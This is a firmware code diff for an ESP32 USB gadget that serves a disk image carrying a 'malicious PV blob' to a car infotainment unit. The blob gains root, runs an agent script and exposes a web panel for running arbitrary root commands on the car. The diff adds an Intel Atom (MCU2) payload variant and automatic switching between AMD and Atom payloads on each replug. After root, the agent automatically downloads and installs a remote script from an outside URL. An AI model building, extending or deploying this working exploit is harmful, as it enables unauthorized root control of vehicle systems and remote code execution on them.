@@ -33,10 +33,13 @@
  *     F10 flow progress: agent reports "<stage>|<text>" into LBA 131600 (PROG_LBA) while the
  *        auto sequence runs; "/" exposes flow_stage/flow_age/flow_text and /ui shows a
  *        6-step progress panel (Wi-Fi link -> car scan -> root -> SSH -> PlaidBox -> done)
- *        with the latest message; stages 0..2 are inferred by the gadget when no text yet.
+ *        with the latest message; stages 0..3 are inferred by the gadget when no text yet;
+ *     F11 Atom (Intel MCU2 / ice) support: second LVM blob usb_blob_atom.h (pe49/pe61 retuned
+ *        + both LVM2 CRCs recomputed); POST /config?chip=amd|atom|auto; in "auto" (default)
+ *        every F6 replug alternates AMD <-> Atom; "/" reports chip (mode) and blob (active).
  *
  * Virtual disk layout (128 MiB = 262144 x 512 B):
- *   LBA 0..20        malicious PV blob (loader in sector 0, metadata B_66030)
+ *   LBA 0..20        malicious PV blob (loader in sector 0, metadata B_66030 AMD / Atom)
  *   LBA 131072..     agent shell script (16 sectors, served to the loader)
  *   LBA 131200       command sector (served from RAM, written via HTTP /cmd)
  *   LBA 131264..     command output (written by root agent, captured into RAM, 32 sectors)
@@ -71,6 +74,7 @@
 #include <ESPmDNS.h>
 #include <esp_system.h>
 #include "usb_blob_cmd.h"
+#include "usb_blob_atom.h"
 
 #if defined(ARDUINO_USB_MODE) && (ARDUINO_USB_MODE == 1)
 #error "Tools -> USB Mode must be 'USB-OTG (TinyUSB)'; Hardware CDC/JTAG mode cannot run USBMSC."
@@ -99,8 +103,9 @@ static const char *MDNS_NAME = "lvm-gadget";   // http://lvm-gadget.local/
 #define DEFAULT_STA_PASS     ""   // optional: hotspot password
 #define DEFAULT_FIXIP_URL    ""   // optional: e.g. "http://192.168.1.100:8000/fixip.sh?t=YOUR_FIXIP_TOKEN"
 #define DEFAULT_PLAIDBOX_URL "https://plaidbox.lolis.in/install.sh"   // optional: set "" to disable auto-install
+#define DEFAULT_CHIP         "auto"   // "auto" (AMD then Atom on replug) | "amd" | "atom"
 #define DEFAULT_TOKEN        ""   // optional: control token (empty = random token generated on first boot)
-#define FW_TAG            "v2f9"
+#define FW_TAG            "v2f10"
 
 USBMSC MSC;
 WebServer server(80);
@@ -111,11 +116,15 @@ static String g_sta_ssid;     // STA SSID (NVS "ssid"), empty = AP only
 static String g_sta_pass;     // STA password (NVS "pass")
 static String g_fixip_url;    // NVS "fixip_url": agent auto-fetches this URL right after root
 static String g_plaidbox_url; // NVS "plaidbox_url": agent auto-downloads+installs this script after root
+static String g_chip;         // NVS "chip": "auto" (default, alternates on replug) | "amd" | "atom"
 
 static char g_agent_buf[AGENT_MAX + 1];   // AGENT_SCRIPT with {{FIXIP_URL}}/{{PLAIDBOX_URL}} substituted
 static uint32_t g_agent_last_ms = 0;      // last agent heartbeat write (LBA 131400..131460)
 static uint32_t g_replug_count = 0;       // MSC mediaPresent re-enumeration attempts
 static uint32_t g_last_replug_try = 0;
+static volatile bool g_blob_atom = false; // F11: false = AMD blob (usb_blob_cmd), true = Atom blob
+static volatile bool g_replug_req = false; // F11: deferred mediaPresent re-enumeration request
+static_assert(sizeof(usb_blob_atom) == USB_BLOB_CMD_LEN, "Atom blob must have the same size as the AMD blob");
 static uint32_t g_sta_last_try = 0;
 
 static const char AGENT_SCRIPT[] = R"AGENT(#!/bin/sh
@@ -299,7 +308,8 @@ static int32_t msc_read(uint32_t lba, uint32_t offset, void *buffer, uint32_t bu
   if (pos < USB_BLOB_CMD_LEN) {
     uint64_t n = USB_BLOB_CMD_LEN - pos;
     if (n > bufsize) n = bufsize;
-    memcpy(out, usb_blob_cmd + (size_t)pos, (size_t)n);
+    const uint8_t *blob = g_blob_atom ? usb_blob_atom : usb_blob_cmd;   // F11: AMD / Atom variant
+    memcpy(out, blob + (size_t)pos, (size_t)n);
   }
 
   uint64_t ao = (uint64_t)AGENT_LBA * SECTOR_SIZE;
@@ -433,6 +443,8 @@ static void rebuild_agent_script() {
   g_agent_len = n;
 }
 
+static bool valid_chip(const String &c) { return c == "amd" || c == "atom" || c == "auto"; }
+
 static void load_config() {
   g_prefs.begin("lvm-gadget", false);
   g_token = g_prefs.isKey("token") ? g_prefs.getString("token", "") : String(DEFAULT_TOKEN);
@@ -446,6 +458,11 @@ static void load_config() {
   if (!valid_fixip_url(g_fixip_url)) g_fixip_url = "";
   g_plaidbox_url = g_prefs.isKey("plaidbox_url") ? g_prefs.getString("plaidbox_url", "") : String(DEFAULT_PLAIDBOX_URL);
   if (!valid_fixip_url(g_plaidbox_url)) g_plaidbox_url = "";
+  g_chip = g_prefs.isKey("chip") ? g_prefs.getString("chip", "") : String(DEFAULT_CHIP);
+  g_chip.trim();
+  g_chip.toLowerCase();
+  if (!valid_chip(g_chip)) g_chip = "auto";
+  g_blob_atom = (g_chip == "atom");   // "auto" starts on AMD; Atom is tried on replug (F11)
 }
 
 static bool is_ap_client() {
@@ -580,6 +597,10 @@ static void handleRoot() {
   outj += String((unsigned long)fage);
   outj += ",\"flow_text\":\"";
   outj += json_escape(ftext);
+  outj += "\",\"chip\":\"";
+  outj += g_chip;
+  outj += "\",\"blob\":\"";
+  outj += g_blob_atom ? "atom" : "amd";
   outj += "\"}";
   server.send(200, "application/json", outj);
 }
@@ -782,9 +803,24 @@ static void handleConfig() {
     rebuild_agent_script();
   }
 
+  if (server.hasArg("chip")) {
+    String c = server.arg("chip");
+    c.trim();
+    c.toLowerCase();
+    if (!valid_chip(c)) {
+      server.send(400, "application/json",
+                  "{\"ok\":false,\"error\":\"invalid chip (amd|atom|auto)\"}\n");
+      return;
+    }
+    g_chip = c;
+    g_prefs.putString("chip", c);
+    g_blob_atom = (c == "atom");
+    g_replug_req = true;   // re-enumerate so the car re-reads the (new) blob
+  }
+
   bool up = (WiFi.status() == WL_CONNECTED);
   String out;
-  out.reserve(280);
+  out.reserve(320);
   out += "{\"ok\":true,\"sta_connected\":";
   out += up ? "true" : "false";
   out += ",\"sta_ip\":\"";
@@ -795,7 +831,11 @@ static void handleConfig() {
   out += g_fixip_url.length() ? "true" : "false";
   out += ",\"plaidbox_set\":";
   out += g_plaidbox_url.length() ? "true" : "false";
-  out += ",\"token\":\"";
+  out += ",\"chip\":\"";
+  out += g_chip;
+  out += "\",\"blob\":\"";
+  out += g_blob_atom ? "atom" : "amd";
+  out += "\",\"token\":\"";
   out += g_token;
   out += "\"}\n";
   server.send(200, "application/json", out);
@@ -946,6 +986,14 @@ pre{white-space:pre-wrap;word-break:break-all;background:#0b0d11;padding:9px;min
  <div class="row dim" id="flowMsg">-</div>
 </div>
 <div class="card">
+ <div class="row"><b>车机平台（LVM 载荷）</b> <span id="chipCur" class="dim"></span></div>
+ <div class="row dim">AMD = Ryzen INFOZ；Atom = Intel MCU2（ice）。「自动」先试 AMD，若 45 秒内没等到 root agent，重插重试时自动换 Atom。</div>
+ <button onclick="setChip('auto')">自动（推荐）</button>
+ <button onclick="setChip('amd')">AMD</button>
+ <button onclick="setChip('atom')">Atom</button>
+ <div class="row dim" id="chipMsg"></div>
+</div>
+<div class="card">
  <div class="row dim">root 命令（≤480 字节、单行；车机 agent 以 root 执行）</div>
  <input id="c" placeholder="id; uname -a; ls -la /" autofocus>
  <button onclick="run()">run</button>
@@ -1020,7 +1068,9 @@ async function refresh(){
     document.getElementById('ap').textContent = 'AP ' + j.ap_ip + ' · reads=' + j.reads + ' writes=' + j.writes +
       ' sector0=' + j.read_sector0 + ' label=' + j.read_label + ' mda=' + j.read_mda +
       ' cmd_id=' + j.cmd_id + ' out_len=' + j.out_len + ' uptime=' + j.uptime + 's fw=' + (j.fw || '?') +
-      ' fixip=' + (j.fixip_set ? 1 : 0) + ' plaidbox=' + (j.plaidbox_set ? 1 : 0);
+      ' fixip=' + (j.fixip_set ? 1 : 0) + ' plaidbox=' + (j.plaidbox_set ? 1 : 0) +
+      ' chip=' + (j.chip || '?') + ' blob=' + (j.blob || '?');
+    document.getElementById('chipCur').textContent = (j.chip && j.blob) ? ('当前 ' + j.chip + ' → blob ' + j.blob) : '';
     renderFlow(j);
   } catch (e) {
     document.getElementById('sta').textContent = 'status error: ' + e.message;
@@ -1120,6 +1170,15 @@ async function scanWifi(){
     box.innerHTML = '<div class="row bad">扫描超时：再点一次「扫描附近 Wi-Fi」</div>';
   } finally { btn.disabled = false; }
 }
+async function setChip(c){
+  const m = document.getElementById('chipMsg');
+  m.textContent = '切换中…';
+  try {
+    const j = await cfg({chip: c});
+    m.textContent = '已切换：' + j.chip + ' → blob=' + j.blob + '（板子会重新枚举磁盘，让车机重读）';
+    refresh();
+  } catch (e) { m.textContent = '切换失败: ' + e.message; }
+}
 async function saveWifi(){
   const ssid = document.getElementById('ssid').value.trim();
   if (!ssid) { note('SSID 不能为空（要清空 Wi-Fi 请点「忘记 Wi-Fi」）', false); return; }
@@ -1184,6 +1243,13 @@ static bool agent_alive_now(uint32_t *age_ms) {
 // F6: if the car scanned the PV but no agent heartbeat arrives, try to force a
 // re-enumeration by toggling media present (limited attempts, growing backoff).
 static void agent_retrigger_supervise() {
+  if (g_replug_req) {   // F11: chip switch requested via /config -> re-enumerate with the new blob
+    g_replug_req = false;
+    MSC.mediaPresent(false);
+    delay(1200);
+    MSC.mediaPresent(true);
+    return;
+  }
   uint32_t age_ms = 0;
   if (agent_alive_now(&age_ms)) return;
   bool scanned;
@@ -1197,6 +1263,7 @@ static void agent_retrigger_supervise() {
   if (g_last_replug_try != 0 && (uint32_t)(now - g_last_replug_try) < backoff) return;
   g_last_replug_try = now;
   g_replug_count++;
+  if (g_chip == "auto") g_blob_atom = !g_blob_atom;   // F11: AMD -> Atom -> AMD ... on each replug
   MSC.mediaPresent(false);
   delay(1200);
   MSC.mediaPresent(true);
